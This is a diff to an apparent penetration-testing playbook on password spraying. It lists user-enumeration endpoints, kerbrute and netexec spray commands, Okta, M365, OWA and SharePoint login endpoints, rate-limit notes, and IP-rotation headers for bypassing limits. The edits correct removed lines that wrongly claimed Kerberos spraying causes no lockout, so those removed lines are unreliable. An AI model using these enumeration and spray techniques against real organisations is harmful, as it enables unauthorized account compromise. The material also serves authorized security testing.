@@ -130,7 +130,7 @@ The spray is only as good as the user list. Gather usernames BEFORE touching any
 |--------|-----------|-------------|-----------------|
 | **LinkedIn / company page** | Scrape employee names → `username-anarchy` | Zero | — |
 | **OneDrive personal site** | `GET /personal/<user>_<domain>_com/_layouts/15/onedrive.aspx` → 302=exists, 404=no | Zero | `m365-entra-attack` |
-| **Kerberos pre-auth** | `kerbrute userenum --dc <DC> --domain <DOMAIN> users.txt` | Zero (KDC_ERR_PREAUTH_REQUIRED does not count as auth failure) | — |
+| **Kerberos pre-auth** | `kerbrute userenum --dc <DC> --domain <DOMAIN> users.txt` | Zero: pre-auth enumeration does not count as a failed logon | — |
 | **NTLM Type-2 decode** | Extract AD domain, NetBIOS name, computer name from anonymous probe | Zero | `hunt-ntlm-info` |
 | **Jira user picker** | `/rest/api/2/user/picker?query=` — public on misconfigured instances | Zero | — |
 | **Jenkins** | `/asynchPeople/` or `/securityRealm/user/<name>/` | Zero | — |
@@ -230,7 +230,7 @@ done
 | Okta /authn | ≤2 attempts per user lifetime; slower than Entra (tuner-different anti-automation) | Authorized engagement |
 | Exchange OWA | Test 5 rapid attempts first; if uniform, spray slowly | `exchange-owa-attack` |
 | SharePoint SOAP | No rate limit observed on SP2013; still go slow | `hunt-sharepoint` |
-| Kerberos (Kerbrute) | No lockout risk from pre-auth probe; spray pace: 1 password per full user list per hour | Public research |
+| Kerberos (Kerbrute) | Pre-auth enumeration is zero-lockout; a password spray with a wrong password increments `badPwdCount` and respects domain lockout, so pace one password per user per lockout window | Public research |
 | IP Rotation Bypass | `X-Forwarded-For`, `X-Real-IP`, `X-Originating-IP`, `CF-Connecting-IP`, `True-Client-IP` | `hunt-brute-force` |
 | NodeZero reference | 2 attempts per hour in production environments | Horizon3.ai (2022) |
 
@@ -311,7 +311,7 @@ hashcat --stdout -r /usr/share/hashcat/rules/best64.rule target_words.txt | sort
 | **M365 ROPC** | `login.microsoftonline.com/common/oauth2/token` | Python `attempt()` with state file | ≤1/user/lifetime | `m365-entra-attack` |
 | **Okta** | `<tenant>.okta.com/api/v1/authn` | curl POST `{"username":"...","password":"..."}` | ≤2/user/lifetime | `okta-attack` |
 | **Exchange OWA** | `/owa/auth.owa` (POST), `/ews/Exchange.asmx` (Basic) | curl HTTP POST or Basic Auth | Test 5 rapid first | `exchange-owa-attack` |
-| **Kerberos (AD)** | KDC (TCP 88) | `kerbrute passwordspray --dc <DC> -d <DOMAIN> users.txt '<password>'` | No lockout from spray | — |
+| **Kerberos (AD)** | KDC (TCP 88) | `kerbrute passwordspray --dc <DC> -d <DOMAIN> users.txt '<password>'` | Counts as a failed logon; respect the domain lockout threshold | — |
 | **SMB / WinRM** | TCP 445 / 5985 | `netexec smb 10.0.0.0/24 -u users.txt -p passwords.txt --continue-on-success` | Per-service | — |
 | **SharePoint SOAP** | `/_vti_bin/Authentication.asmx` | POST SOAP Login envelope | No rate limit on SP2013 farms | `hunt-sharepoint` |
 | **WordPress XMLRPC** | `/xmlrpc.php` | `system.multicall` batches hundreds in 1 request | None observed | `hunt-auth-bypass` |
